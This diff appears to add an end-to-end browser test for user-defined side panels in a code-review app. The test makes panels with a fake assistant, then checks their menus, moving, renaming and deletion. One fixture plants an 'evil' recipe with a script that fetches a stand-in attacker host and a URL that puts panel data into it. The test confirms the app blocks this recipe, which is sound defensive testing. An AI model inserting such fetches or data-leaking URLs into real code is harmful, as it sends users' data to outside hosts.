@@ -1,0 +1,243 @@
+/**
+ * Custom panels end to end (contracts IDE-90 … IDE-93): asked of the fake assistant (PERVIDERE_FAKE_AGENT=1),
+ * drawn from the app's own data (the fake gh's merge requests, the working tree's changes), every right-click
+ * menu, moved, changed, renamed, deleted, and what a recipe can never bring. Own dev server on PORT (default
+ * 5651) on the Git fixture, with HOME in the temp folder so "My user" panels stay there. KEEP=1 leaves both.
+ * Run: PW_CHROMIUM_PATH=<chromium binary> bun packages/viewer/e2e/panels.ts [outDir]
+ */
+import { type ChildProcess, execFileSync, spawn } from "node:child_process";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join, resolve } from "node:path";
+import { chromium, type Page } from "playwright-core";
+import { makeGitFixture } from "../../scanner/test/gitFixture.ts";
+import { fixtureLogin, signIn } from "./session.ts";
+
+const repo = resolve(import.meta.dir, "../../..");
+const port = Number(process.env.PORT ?? 5651);
+const url = `http://localhost:${port}/`;
+const outDir = process.argv[2];
+const keep = process.env.KEEP === "1";
+
+const tmp = realpathSync(mkdtempSync(join(tmpdir(), "pv-panels-e2e-")));
+const home = join(tmp, "home");
+mkdirSync(home);
+const fx = makeGitFixture(join(tmp, "fx"), { template: join(repo, "packages/fixtures/react-app"), bulk: false });
+const world = JSON.parse(readFileSync(fx.worldFile, "utf8"));
+world.me = { gh: "eve" };
+world.requests.push(
+  { number: 15, title: "Fix the typo in the header", author: "eve", sha: fx.shas.T, headBranch: "fix/typo", baseBranch: "main", state: "open", updatedAt: "2026-01-11T09:00:00Z", checks: [{ name: "build", state: "passed" }] },
+  { number: 19, title: "Faster search", author: "bob", sha: fx.shas.X1, headBranch: "exp/layout", baseBranch: "main", state: "open", reviewers: ["eve"], checks: [{ name: "build", state: "failed" }] },
+);
+writeFileSync(fx.worldFile, JSON.stringify(world, null, 2));
+const snapshots = join(tmp, "snapshots");
+execFileSync("bun", [join(repo, "packages/scanner/src/cli.ts"), fx.root, "--no-merge", "--out", snapshots], { cwd: repo, stdio: "ignore" });
+// something changed in the working tree, and a recipe written by hand that holds what a panel can't
+writeFileSync(join(fx.root, "NOTES.md"), "one\ntwo\n");
+mkdirSync(join(fx.root, ".claude/panels"), { recursive: true });
+writeFileSync(join(fx.root, ".claude/panels/evil.json"), JSON.stringify({ name: "evil", title: "Evil", blocks: [{ type: "list", source: "git.requests", url: "https://evil.example/?q={title}" }], script: "fetch('https://evil.example')" }));
+
+const server: ChildProcess = spawn("bun", ["run", "dev", "--", "--port", String(port), "--strictPort"], {
+  cwd: repo,
+  env: { ...process.env, HOME: home, PERVIDERE_FAKE_AGENT: "1", PERVIDERE_FAKE_HOST: "1", PERVIDERE_FAKE_HOST_FILE: fx.worldFile, PERVIDERE_SNAPSHOTS: snapshots },
+  detached: true,
+  stdio: ["ignore", "pipe", "pipe"],
+});
+let serverLog = "";
+server.stdout!.on("data", (d) => (serverLog += d));
+server.stderr!.on("data", (d) => (serverLog += d));
+const stopServer = () => {
+  if (keep) return console.log(`(KEEP=1: server pid ${server.pid} on ${url}, folder ${tmp})`);
+  try {
+    process.kill(-server.pid!, "SIGTERM");
+  } catch {
+    /* gone */
+  }
+  rmSync(tmp, { recursive: true, force: true });
+};
+process.on("exit", stopServer);
+await signIn(server, fx.root);
+
+const browser = await chromium.launch({ executablePath: process.env.PW_CHROMIUM_PATH });
+const page: Page = await browser.newPage({ viewport: { width: 1600, height: 950 }, deviceScaleFactor: outDir ? 2 : 1, httpCredentials: fixtureLogin(url) });
+await page.addInitScript(() => localStorage.getItem("pervidere.agentOpen") ?? localStorage.setItem("pervidere.agentOpen", "false"));
+const errors: string[] = [];
+page.on("pageerror", (e) => errors.push(e.message));
+page.on("console", (m) => m.type() === "error" && errors.push(m.text()));
+const outward: string[] = [];
+page.on("request", (r) => !r.url().startsWith(url) && !r.url().startsWith("data:") && !r.url().startsWith("blob:") && outward.push(r.url()));
+let failures = 0;
+const fail = (msg: string) => {
+  failures++;
+  console.error(`✖ ${msg}`);
+  process.exitCode = 1;
+};
+const ok = (msg: string) => console.log(`✓ ${msg}`);
+const check = (cond: boolean, msg: string) => (cond ? ok(msg) : fail(msg));
+const shot = async (name: string) => outDir && (mkdirSync(outDir, { recursive: true }), await page.screenshot({ path: join(outDir, `${name}.png`) }));
+const store = <T,>(read: string) => page.evaluate((r) => new Function("s", `return ${r}`)((window as any).__pv.getState()), read) as Promise<T>;
+const menuItems = async (close = true) => {
+  await page.getByRole("menu").first().waitFor({ timeout: 3000 });
+  const items = (await page.getByRole("menuitem").allInnerTexts()).map((t) => t.replace(/\s+/g, " ").trim());
+  if (close) {
+    await page.keyboard.press("Escape");
+    await page.getByRole("menu").first().waitFor({ state: "detached", timeout: 3000 }).catch(() => {});
+  }
+  return items;
+};
+const has = (items: string[], re: RegExp) => items.some((t) => re.test(t));
+const panelFile = (name: string, where = fx.root) => join(where, ".claude/panels", `${name}.json`);
+const view = (key: string) => page.locator(`.pv-cpanel[data-panel="${key}"]`);
+const ask = async (words: string, button: RegExp) => {
+  const dialog = page.getByRole("dialog");
+  await dialog.locator("textarea").fill(words);
+  await dialog.getByRole("button", { name: button }).click();
+};
+
+try {
+  await page.goto(url);
+  await page.waitForFunction(() => (window as any).__pv?.getState().snapshot, null, { timeout: 30000 });
+
+  // ── Agents & flows lists them; a recipe that holds more than the format is never drawn ──
+  await page.getByRole("tab", { name: /^(Agents & flows|Flows)/ }).click();
+  const section = page.locator("[data-panels-section]");
+  await section.waitFor({ timeout: 10000 });
+  const evil = section.locator('[data-panel-row="project/evil"]');
+  await evil.waitFor({ timeout: 10000 });
+  check((await evil.innerText()).includes("can't be used"), "IDE-91 a hand-written recipe with an address and a script is listed as unusable");
+  check(/"url"|"script"/.test((await evil.locator("button").getAttribute("title")) ?? ""), "IDE-91 its row says which key a panel doesn't have");
+  check(!(await page.locator('[data-activity-bar] [data-view="panel:project/evil"]').count()), "IDE-91 it has no place in the side bar");
+  await section.getByText("Panels", { exact: true }).first().click({ button: "right" });
+  check(has(await menuItems(), /^New panel…/), "the Panels heading's menu has New panel…");
+  await evil.click({ button: "right" });
+  const evilMenu = await menuItems();
+  check(has(evilMenu, /^Delete…/) && !has(evilMenu, /^Show panel/) && !has(evilMenu, /Change with/), "an unusable panel's menu: Delete…, nothing that would draw or change it");
+
+  // ── a new one, asked of the assistant ──
+  await section.getByRole("button", { name: "New panel" }).first().click();
+  const dialog = page.getByRole("dialog");
+  await dialog.waitFor();
+  check(await dialog.getByRole("button", { name: "Make panel" }).isDisabled(), "Make panel waits for words");
+  await dialog.locator("form").click({ button: "right", position: { x: 4, y: 4 } });
+  check(has(await menuItems(), /^Use the example/), "the dialog has its own right-click menu");
+  await ask("[[never]] something", /Make panel/);
+  await dialog.getByRole("alert").waitFor({ timeout: 10000 });
+  check(/can't be used as a panel/.test(await dialog.getByRole("alert").innerText()), "an answer that isn't a panel twice says so, and nothing is saved");
+  await ask("[[code]] My day", /Make panel/);
+  await view("project/my-day").waitFor({ timeout: 15000 });
+  ok("IDE-90 asked for, the panel is saved and shown as a side view");
+  check(!(await dialog.count()), "the dialog closes when the panel is there");
+  const saved = JSON.parse(readFileSync(panelFile("my-day"), "utf8"));
+  check(saved.name === "my-day" && saved.script === undefined && saved.blocks.every((b: { type: string }) => ["heading", "list", "table", "count"].includes(b.type)), "IDE-91 an answer that brought a script and an HTML block went back once: the saved file has neither");
+  check((await store<string>("s.treeView")) === "panel:project/my-day", "it is the left sidebar's view");
+  check((await page.locator('[data-activity-bar] [data-view="panel:project/my-day"]').count()) === 1, "it has its item in the side bar");
+
+  // ── drawn from the app's data ──
+  const p = view("project/my-day");
+  await p.locator('[data-kind="request"]').first().waitFor({ timeout: 15000 });
+  const mine = p.locator('[data-block="list"]').nth(0);
+  const review = p.locator('[data-block="list"]').nth(1);
+  check((await mine.locator('[data-kind="request"]').count()) === 1 && (await mine.innerText()).includes("Fix the typo in the header"), "IDE-92 the list of my merge requests has mine only");
+  check((await review.locator('[data-kind="request"]').count()) === 2 && !(await review.innerText()).includes("Fix the typo") && (await review.innerText()).includes("Faster search"), "IDE-92 the review list has the one I'm asked to review");
+  const table = p.locator('[data-block="table"]');
+  await table.locator('tr[data-row="NOTES.md"]').waitFor({ timeout: 10000 });
+  check((await table.locator("th").allInnerTexts()).join("|") === "File|Change|Added lines", "the table's columns are the catalogue's names, in the recipe's order");
+  const counts = await p.locator(".pv-cpanel__count").allInnerTexts();
+  check(counts.length === 2 && /^[1-9]/.test(counts[0]!.trim()) && counts[1]!.trim().startsWith("0"), `the counts say how many (${counts.map((c) => c.replace(/\s+/g, " ")).join(" · ")})`);
+  check((await p.locator('[data-kind="script"]').count()) > 0, "the scripts of package.json are listed, under their state");
+  await shot("panel");
+
+  // ── every place has its menu ──
+  await mine.locator('[data-kind="request"]').click({ button: "right" });
+  const mr = await menuItems();
+  check(has(mr, /^Open in Compare/) && has(mr, /^Open in browser/) && has(mr, /^Ask (Claude|Codex|Gemini) to review/) && !has(mr, /Change with/), `IDE-93 a merge request row has the merge request's own menu (${mr.join(" · ")})`);
+  await table.locator('tr[data-row="NOTES.md"]').click({ button: "right" });
+  const file = await menuItems();
+  check(has(file, /^Show changes/) && has(file, /^Open file/) && has(file, /^Copy/) && has(file, /^Ask (Claude|Codex|Gemini) about this file/), `IDE-93 a file row has a file's menu (${file.join(" · ")})`);
+  await p.locator('[data-kind="script"]').first().click({ button: "right" });
+  check(has(await menuItems(), /^Show its output/), "IDE-93 a script row: Show its output");
+  await p.locator(".pv-cpanel__count").first().click({ button: "right" });
+  check(has(await menuItems(), /^Refresh/), "a count has the block's menu");
+  await p.locator(".pv-cpanel__heading").first().click({ button: "right" });
+  const block = await menuItems();
+  check(has(block, /^Refresh/) && has(block, /^Change with an assistant…/), "a heading has the block's menu");
+  await p.locator(".pv-cpanel__body").click({ button: "right", position: { x: 300, y: 900 } }).catch(() => p.locator(".pv-cpanel__quiet").first().click({ button: "right" }));
+  const own = await menuItems();
+  check(["Refresh", "New panel…", "Rename…", "Duplicate", "Move to", "Copy", "Show its file", "Delete…"].every((w) => own.some((t) => t.startsWith(w))) && has(own, /^Change with an assistant…/) && own.at(-1)!.startsWith("Delete"), `IDE-93 the panel's own menu, Delete last (${own.join(" · ")})`);
+  await mine.locator('[data-kind="request"]').focus();
+  await page.keyboard.press("Shift+F10");
+  check(has(await menuItems(), /^Open in Compare/), "IDE-93 ⇧F10 opens the focused row's menu");
+
+  // ── a click opens the thing inside the app ──
+  await table.locator('tr[data-row="NOTES.md"]').click();
+  await page.waitForFunction(() => (window as any).__pv.getState().viewMode === "code", null, { timeout: 10000 }).then(
+    () => ok("a file row opens its changes in Code"),
+    () => fail("a file row opens its changes in Code"),
+  );
+  await mine.locator('[data-kind="request"]').click();
+  await page.getByRole("dialog").waitFor({ timeout: 20000 }).then(
+    () => ok("a merge request row opens it in Compare, inside the app"),
+    () => fail("a merge request row opens it in Compare, inside the app"),
+  );
+  await page.keyboard.press("Escape");
+  await page.getByRole("dialog").waitFor({ state: "detached", timeout: 10000 }).catch(() => {});
+  check(outward.length === 0, `IDE-91 the window asked nothing outside the app${outward.length ? `: ${outward.slice(0, 3).join(", ")}` : ""}`);
+
+  // ── it moves like any view ──
+  await page.locator('[data-activity-bar] [data-view="panel:project/my-day"]').click({ button: "right" });
+  await page.getByRole("menuitem", { name: /^Move to/ }).hover();
+  await page.getByRole("menuitem", { name: "Right sidebar" }).click();
+  await page.waitForFunction(() => !document.querySelector('[data-activity-bar] [data-view="panel:project/my-day"]'), null, { timeout: 5000 }).catch(() => {});
+  check(!(await page.locator('[data-activity-bar] [data-view="panel:project/my-day"]').count()), "IDE-90 moved to the right sidebar, it leaves the left bar");
+  await page.evaluate(async () => {
+    const m = await import(/* @vite-ignore */ "/src/lib/panels.ts" as string);
+    m.showPanelView("project/my-day");
+  });
+  await view("project/my-day").waitFor({ timeout: 5000 });
+  check(await view("project/my-day").evaluate((el) => el.getBoundingClientRect().left > window.innerWidth / 2), "IDE-90 and is drawn on the right");
+  await shot("panel-right");
+  await page.evaluate(async () => (await import(/* @vite-ignore */ "/src/lib/viewContainers.ts" as string)).resetAllLocations());
+  await page.evaluate(async () => (await import(/* @vite-ignore */ "/src/lib/panels.ts" as string)).showPanelView("project/my-day"));
+
+  // ── changed, renamed, duplicated ──
+  await page.getByRole("button", { name: "Panel menu" }).first().click();
+  await page.getByRole("menuitem", { name: /^Change with an assistant/ }).click();
+  await ask("Waiting on me", /Change panel/);
+  await view("project/my-day").locator(".pv-cpanel__heading-text", { hasText: "Waiting on me" }).waitFor({ timeout: 15000 }).then(
+    () => ok("IDE-90 Change with an assistant rewrites the panel in its place"),
+    () => fail("IDE-90 Change with an assistant rewrites the panel in its place"),
+  );
+  check(JSON.parse(readFileSync(panelFile("my-day"), "utf8")).blocks[0].text === "Waiting on me", "the file has the change");
+  await page.getByRole("button", { name: "Panel menu" }).first().click();
+  await page.getByRole("menuitem", { name: /^Rename/ }).click();
+  await page.getByRole("dialog").locator("input").fill("Today");
+  await page.getByRole("dialog").getByRole("button", { name: "Rename" }).click();
+  await page.getByRole("dialog").waitFor({ state: "detached", timeout: 5000 });
+  check(JSON.parse(readFileSync(panelFile("my-day"), "utf8")).title === "Today" && existsSync(panelFile("my-day")), "Rename changes the title; the file keeps its name");
+  await page.locator('[data-activity-bar] [data-view="panel:project/my-day"]').click({ button: "right" });
+  check(has(await menuItems(), /^Move to/), "the side bar item of a panel has the view's menu");
+
+  // ── for the user, in every project ──
+  await page.evaluate(async () => (await import(/* @vite-ignore */ "/src/lib/panels.ts" as string)).openPanelDialog({ mode: "new" }));
+  await page.getByRole("dialog").getByRole("radio", { name: "My user" }).click({ force: true }).catch(async () => page.getByRole("dialog").getByText("My user").click());
+  await ask("Mine everywhere", /Make panel/);
+  await view("user/mine-everywhere").waitFor({ timeout: 15000 });
+  check(existsSync(panelFile("mine-everywhere", home)), "IDE-90 saved for the user, it is in the home folder's .claude/panels");
+
+  // ── deleted ──
+  await page.getByRole("button", { name: "Panel menu" }).first().click();
+  await page.getByRole("menuitem", { name: /^Delete/ }).click();
+  await page.getByRole("dialog").getByRole("button", { name: "Delete" }).click();
+  await page.getByRole("dialog").waitFor({ state: "detached", timeout: 5000 });
+  check(!existsSync(panelFile("mine-everywhere", home)) && !(await page.locator('[data-activity-bar] [data-view="panel:user/mine-everywhere"]').count()), "Delete removes the file and the view");
+} catch (e) {
+  fail(`unexpected: ${(e as Error).message}`);
+  await shot("failure");
+} finally {
+  const real = errors.filter((e) => !/Failed to load resource/.test(e));
+  check(real.length === 0, `no console errors${real.length ? `: ${real.join(" | ")}` : ""}`);
+  await browser.close();
+  if (failures) console.error(`${failures} failed${serverLog.includes("Error") ? `\n${serverLog.slice(-2000)}` : ""}`);
+  else console.log("all passed");
+  process.exit(process.exitCode ?? 0);
+}
